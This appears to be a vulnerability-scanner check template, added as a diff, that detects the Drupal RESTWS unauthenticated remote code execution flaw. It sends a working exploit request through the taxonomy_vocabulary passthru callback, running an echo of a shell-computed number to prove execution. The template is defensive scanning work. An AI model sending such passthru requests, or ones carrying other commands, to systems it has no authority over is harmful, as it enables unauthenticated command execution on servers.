@@ -1,0 +1,137 @@
+# Drupal RESTWS module — remote code execution through the page callback (SA-CONTRIB-2016-040, no CVE)
+#
+# The RESTful Web Services (restws) module for Drupal 7 lets a request of the form
+# /index.php?q=taxonomy_vocabulary/<name>/<function>/<argument> call an arbitrary PHP function with the
+# argument, so passthru/<command> runs an operating system command as the web server user. Unauthenticated.
+#
+# Detection (QoD 97):
+#   1. GET <dir>/ must look like Drupal (a Drupal generator header or meta tag, or Drupal.settings), for the
+#      directories "", /drupal.
+#   2. GET <dir>/index.php?q=taxonomy_vocabulary/noctis/passthru/echo NOCTIS$((A-B)) (percent-encoded), with A and B
+#      random six-digit numbers. Only a server that ran the command prints NOCTIS followed by the difference A-B, a
+#      value that is never sent, so a page that reflects the query cannot match. If the shell lacks $((..)), the
+#      proof is retried with `expr A - B`.
+# The command only prints a number; nothing is written on the target. Because it executes a command the feed is
+# tagged intrusive (category rce).
+#
+# Ported from OpenVAS/Greenbone NVT 2016/gb_drupal_restws_rce_07_16.nasl. Differences: the NASL runs `id` and matches
+# its output; this feed prints a computed value instead, and fingerprints Drupal itself rather than reusing a
+# prior detection.
+uid: d4f1a8c6-3b92-4e57-8a0d-61c7e92b5f38
+name: "Drupal RESTWS module taxonomy_vocabulary passthru remote code execution"
+description: |
+  The RESTful Web Services (restws) module of Drupal 7 dispatches /index.php?q=taxonomy_vocabulary/<name>/<function>/<argument>
+  to an arbitrary PHP function, so an unauthenticated attacker can run operating system commands through passthru.
+
+  The check first requests the site root (and /drupal) and continues only when the page looks like Drupal. It then
+  requests the page callback with passthru and a command that prints NOCTIS followed by the difference of two random
+  numbers, computed by the shell (and, if that gives no proof, by expr). The finding fires only when that difference
+  comes back, which proves the command ran; a page that echoes the request cannot produce it. The command only
+  prints a number and writes nothing.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [drupal, restws, php, rce, command-injection, pre-auth, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.drupal.org/node/2765567"
+  # OpenVAS/Greenbone NASL 2016/gb_drupal_restws_rce_07_16.nasl
+
+steps:
+  - id: build
+    action: script
+    code: |
+      let a = rand_int(800000, 999999);
+      let b = rand_int(100000, 299999);
+      let d = a - b;
+      let pre = "/index.php?q=taxonomy_vocabulary/noctis/passthru/";
+      #{ want: "NOCTIS" + d,
+         p1: pre + "echo%20NOCTIS%24((" + a + "-" + b + "))",
+         p2: pre + "echo%20NOCTIS%60expr%20" + a + "%20-%20" + b + "%60" }
+    store_as: q
+
+  # One pass per directory: the pre-init steps and every following step run once per value.
+  - id: init-home
+    action: set_var
+    var_name: home
+    var_value: {status: 0, headers: {}, body: ""}
+    loop:
+      over: ["", "/drupal"]
+      var: ddir
+
+  - id: init-r1
+    action: set_var
+    var_name: r1
+    var_value: {status: 0, body: ""}
+
+  - id: init-r2
+    action: set_var
+    var_name: r2
+    var_value: {status: 0, body: ""}
+
+  - id: home
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{ddir}}/"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: home
+
+  - id: gate
+    action: script
+    code: |
+      let b = if type_of(home.body) == "string" { home.body } else { "" };
+      let g = "";
+      if type_of(home.headers) == "map" && home.headers.contains("x-generator") { g = home.headers["x-generator"]; }
+      #{ ok: stridx(g, "Drupal") >= 0 || stridx(b, "Drupal.settings") >= 0 || stridx(b, "content=\"Drupal") >= 0 }
+    store_as: gate
+
+  - id: run1
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{ddir}}{{q.p1}}"
+    condition: "gate.ok"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 20
+    store_as: r1
+
+  - id: run2
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{ddir}}{{q.p2}}"
+    condition: 'gate.ok && !(type_of(r1.body) == "string" && stridx(r1.body, q.want) >= 0)'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 20
+    store_as: r2
+
+  - id: check
+    action: script
+    code: |
+      let b1 = if type_of(r1.body) == "string" { r1.body } else { "" };
+      let b2 = if type_of(r2.body) == "string" { r2.body } else { "" };
+      #{ ok: gate.ok && ((r1.status == 200 && stridx(b1, q.want) >= 0) || (r2.status == 200 && stridx(b2, q.want) >= 0)) }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Drupal RESTWS module taxonomy_vocabulary passthru remote code execution"
+        description: "The Drupal RESTWS page callback ran a shell command through passthru: the page printed the difference of two random numbers that was computed on the server and never sent, which proves unauthenticated command execution."
+        remediation: "Update the RESTful Web Services (restws) module to a fixed release (7.x-2.6 or later) or disable it."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "GET {{ddir}}/index.php?q=taxonomy_vocabulary/noctis/passthru/echo NOCTIS<A-B> returned the server-computed value {{q.want}}"
+      stop: true
